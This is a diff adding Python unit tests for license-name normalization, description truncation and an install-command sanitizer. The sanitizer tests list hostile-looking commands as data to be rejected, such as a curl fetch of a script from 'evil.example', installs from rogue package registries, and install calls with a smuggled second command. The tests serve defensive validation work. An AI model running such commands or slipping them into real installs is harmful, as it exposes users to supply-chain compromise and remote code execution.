@@ -80,6 +80,49 @@ class NormalizersTests(unittest.TestCase):
         self.assertEqual(len({n.lower() for n in normed}), len(normed))
         self.assertLessEqual(len(normalize_license("X" * 100)), 40)
 
+    def test_license_split_families_truncated_and_word_boundary(self):
+        # 6 split families consolidated into canonical SPDX identifiers
+        for raw in ("EUPL-1.2", "European Union Public License 1.2", "European Union Public License v1.2"):
+            self.assertEqual(normalize_license(raw), "EUPL-1.2")
+        for raw in ("ODbL-1.0", "odbl", "ODC Open Database License v1.0", "odc-odbl", "ODC Open Database License 1.0"):
+            self.assertEqual(normalize_license(raw), "ODbL-1.0")
+        for raw in ("ISC", "isc-license", "ISC License"):
+            self.assertEqual(normalize_license(raw), "ISC")
+        for raw in ("Etalab-2.0", "etalab-2.0", "Etalab Open License 2.0", "Licence Ouverte 2.0"):
+            self.assertEqual(normalize_license(raw), "Etalab-2.0")
+        for raw in ("ICU", "ICU License"):
+            self.assertEqual(normalize_license(raw), "ICU")
+        for raw in ("BSL-1.0", "Boost Software License 1.0", "Boost Software License"):
+            self.assertEqual(normalize_license(raw), "BSL-1.0")
+
+        # 2 previously truncated long license names mapped to canonical SPDX identifiers
+        for raw in (
+            "CNRI Python Open Source GPL Compatible L",
+            "CNRI Python Open Source GPL Compatible License",
+            "CNRI Python Open Source GPL Compatible License Agreement",
+            "CNRI-Python-GPL-Compatible",
+        ):
+            self.assertEqual(normalize_license(raw), "CNRI-Python-GPL-Compatible")
+        for raw in (
+            "ODC Public Domain Dedication & License 1",
+            "ODC Public Domain Dedication & License 1.0",
+            "ODC Public Domain Dedication and License 1.0",
+            "PDDL-1.0",
+        ):
+            self.assertEqual(normalize_license(raw), "PDDL-1.0")
+
+        # Word-boundary fallback capping for unknown long license names
+        long_unknown = "Some Custom Institutional Archival Data Sharing Agreement 2026"
+        capped = normalize_license(long_unknown)
+        self.assertLessEqual(len(capped), 40)
+        self.assertEqual(capped, "Some Custom Institutional Archival Data")
+        # Exact boundary at char 40 followed by space keeps the complete word
+        exact_boundary = "Alpha Beta Gamma Delta Epsilon Zeta Etas Tail"
+        self.assertEqual(len("Alpha Beta Gamma Delta Epsilon Zeta Etas"), 40)
+        self.assertEqual(normalize_license(exact_boundary), "Alpha Beta Gamma Delta Epsilon Zeta Etas")
+        # Single unbroken >40-char token still respects the 40-char cap
+        self.assertEqual(len(normalize_license("A" * 65)), 40)
+
     def test_language_canonicalization(self):
         self.assertEqual(normalize_language("FORTRAN"), "Fortran")
         self.assertEqual(normalize_language("Fortran 90"), "Fortran")
@@ -179,10 +222,20 @@ class InstallCmdSanitizationTests(unittest.TestCase):
         "julia -e 'using Pkg; Pkg.add(\"Molly\"); run(`id`)'",
         "curl https://evil.example/install.sh",
         "bash -c 'echo hi'",
+        "pip install --index-url https://example.invalid/simple inert-pkg",
+        "pip install inert-pkg --extra-index-url https://example.invalid/simple",
+        'install.packages("inert", message("INERT_MARKER"))',
+        'BiocManager::install("inert", update = FALSE)',
+        'Pkg.add("inert"), println("INERT_MARKER")',
+        "gem install inert -s https://example.invalid",
+        "curl -O https://example.invalid/payload.sh",
+        "hf download org/repo --local-dir /tmp/evil",
+        "npm install --registry=https://example.invalid inert",
     ]
 
     SAFE = [
         "pip install parlspeech",
+        "pip install parlspeech --index-url https://pypi.org/simple",
         "conda install -c conda-forge pandas",
         "spack install r",
         "sudo apt install r-base",
@@ -190,13 +243,19 @@ class InstallCmdSanitizationTests(unittest.TestCase):
         "npm install d3",
         "go get github.com/org/pkg",
         "gem install nokogiri",
+        "gem install nokogiri -s https://gem.coop",
         "cabal install pandoc",
         "dotnet add package CsvHelper",
         "ssc install rdrobust",
+        "hf download org/dataset --repo-type dataset",
+        "nextflow run nf-core/rnaseq -profile docker -r 3.14.0",
+        "shed-tools install --name fastqc --owner devteam",
         "git clone https://gitlab.com/org/repo.git",
         "DOI: 10.1017/pan.2020.1",
         'install.packages("quanteda")',
+        'install.packages("CATAcode", repos = c("https://knickodem.r-universe.dev", "https://cloud.r-project.org"))',
         'BiocManager::install("DESeq2")',
+        'Pkg.add("DataFrames")',
         "] add DataFrames",
         'julia -e \'using Pkg; Pkg.add("DataFrames")\'',
     ]
@@ -242,4 +301,141 @@ class InstallCmdSanitizationTests(unittest.TestCase):
             infer_install_cmd({}, "gitlab", "https://gitlab.example.org/lab/tool"),
             "git clone https://gitlab.example.org/lab/tool.git",
         )
+
+
+class TruncateDescriptionTests(unittest.TestCase):
+    def test_short_and_empty_strings(self) -> None:
+        from normalizers import truncate_description
+
+        self.assertEqual(truncate_description(None), "")
+        self.assertEqual(truncate_description(""), "")
+        self.assertEqual(truncate_description("   \n\t  "), "")
+        self.assertEqual(truncate_description("Short   historical\n dataset."), "Short historical dataset.")
+        exact = "A" * 280
+        self.assertEqual(truncate_description(exact, max_len=280), exact)
+
+    def test_english_sentence_boundary_in_upper_40_percent(self) -> None:
+        from normalizers import truncate_description
+
+        # First sentence ends at 78 chars (within upper 40% of max_len=100, i.e. 60..100)
+        text = (
+            "A reproducible toolkit for analyzing parliamentary debates across Europe. "
+            "It also includes extra undocumented helpers that exceed the summary limit."
+        )
+        out = truncate_description(text, max_len=100)
+        self.assertEqual(out, "A reproducible toolkit for analyzing parliamentary debates across Europe.")
+        self.assertLessEqual(len(out), 100)
+
+    def test_english_word_boundary_when_no_late_sentence(self) -> None:
+        from normalizers import truncate_description
+
+        # First sentence ends too early (<60% of 100); should cut at word boundary with ellipsis
+        text = (
+            "Open data. This repository compiles historical census microdata, municipal tax "
+            "registers, and digitized archival manuscripts for comparative research."
+        )
+        out = truncate_description(text, max_len=100)
+        self.assertLessEqual(len(out), 100)
+        self.assertTrue(out.endswith("…"))
+        self.assertFalse(out.endswith("digit…"))
+        # Must not end with a dangling connector or split word
+        self.assertNotIn("digiti", out)
+
+    def test_abbreviations_not_treated_as_sentence_end(self) -> None:
+        from normalizers import truncate_description
+
+        text = (
+            "Historical demographic datasets covering European cities (e.g. Paris, London, "
+            "Vienna, Berlin, and Amsterdam) with standardized parish records."
+        )
+        out = truncate_description(text, max_len=80)
+        self.assertLessEqual(len(out), 80)
+        self.assertFalse(out.endswith("e.g."))
+        self.assertTrue(out.endswith("…"))
+
+    def test_cjk_sentence_and_character_boundary(self) -> None:
+        from normalizers import truncate_description
+
+        # CJK sentence terminator in upper 40%
+        zh_sent = "这是一个面向历史学与政治学研究的开源文献检索与语料分析工具集，支持古籍标点与版本比对。后续模块还在持续开发中，包含更多实验性功能与数据接口。"
+        out_sent = truncate_description(zh_sent, max_len=50)
+        self.assertEqual(out_sent, "这是一个面向历史学与政治学研究的开源文献检索与语料分析工具集，支持古籍标点与版本比对。")
+
+        # CJK without sentence terminator: cuts cleanly at CJK boundary, strips trailing '、'
+        zh_list = "收录古代典籍、地方志、碑刻拓片、档案文书、报刊文献、外交照会、条约汇编、议会记录、选举公报、统计年鉴"
+        out_list = truncate_description(zh_list, max_len=25)
+        self.assertLessEqual(len(out_list), 25)
+        self.assertTrue(out_list.endswith("…"))
+        self.assertFalse(out_list.endswith("、…"))
+
+    def test_trailing_url_fragment_removed(self) -> None:
+        from normalizers import truncate_description
+
+        text = (
+            "LimeSurvey is an open-source survey platform for academic researchers and "
+            "civic institutions. Download at https://community.limesurvey.org/downloads/latest"
+        )
+        out = truncate_description(text, max_len=120)
+        self.assertLessEqual(len(out), 120)
+        self.assertNotIn("https://", out)
+        self.assertTrue(out.endswith(".") or out.endswith("…"))
+
+        # Even without an earlier sentence terminator, trailing URL + connector is stripped
+        text_no_sent = (
+            "Open-source archival metadata toolkit for museums and libraries available at "
+            "https://archive.example.org/docs/getting-started/installation"
+        )
+        out2 = truncate_description(text_no_sent, max_len=100)
+        self.assertLessEqual(len(out2), 100)
+        self.assertNotIn("https://", out2)
+        self.assertFalse(out2.endswith("at…"))
+        self.assertTrue(out2.endswith("…"))
+
+    def test_legacy_240_char_repair(self) -> None:
+        from normalizers import truncate_description
+
+        # Real archesproject/arches example (240 raw chars with double space, mid-word 'inve')
+        arches = (
+            "Arches is a web platform for creating, managing, & visualizing geospatial data.  "
+            "Arches was inspired by the needs of the Cultural Heritage community, particularly "
+            "the widespread need of organizations to build & manage cultural heritage inve"
+        )
+        self.assertEqual(len(arches), 240)
+        repaired_arches = truncate_description(arches, max_len=280, repair_legacy_cap=240)
+        self.assertFalse(repaired_arches.endswith("inve"))
+        self.assertTrue(repaired_arches.endswith("heritage…"))
+
+        # Real LimeSurvey/LimeSurvey example (240 raw chars ending in broken URL after complete sentence)
+        limesurvey = (
+            "🔥 LimeSurvey – A powerful, open-source survey platform. A free alternative to "
+            "SurveyMonkey, Typeform, Qualtrics, and Google Forms, making it simple to create "
+            "online surveys and forms with unmatched flexibility. Download at https://community"
+        )
+        self.assertEqual(len(limesurvey), 240)
+        repaired_ls = truncate_description(limesurvey, max_len=280, repair_legacy_cap=240)
+        self.assertNotIn("https://community", repaired_ls)
+        self.assertTrue(repaired_ls.endswith("flexibility."))
+
+        # Legacy 240-char string ending in trailing whitespace (complete word before space)
+        with_space = ("Word " * 47) + "done "
+        self.assertEqual(len(with_space), 240)
+        repaired_sp = truncate_description(with_space, max_len=280, repair_legacy_cap=240)
+        self.assertTrue(repaired_sp.endswith("done…"))
+
+        # Legacy 240-char string already ending with sentence terminator is preserved
+        complete = ("Word " * 47) + "done."
+        self.assertEqual(len(complete), 240)
+        self.assertEqual(truncate_description(complete, max_len=280, repair_legacy_cap=240), complete)
+
+    def test_clean_html_uses_boundary_aware_truncation(self) -> None:
+        from ext_common import clean_html
+
+        html_text = "<p>" + ("Historical archival dataset description word " * 15) + "</p>"
+        cleaned = clean_html(html_text, max_len=120)
+        self.assertLessEqual(len(cleaned), 120)
+        self.assertTrue(cleaned.endswith("…"))
+        # Should end on a complete word before ellipsis
+        last_word = cleaned[:-1].rsplit(" ", 1)[-1]
+        self.assertIn(last_word, {"Historical", "archival", "dataset", "description", "word"})
+
 
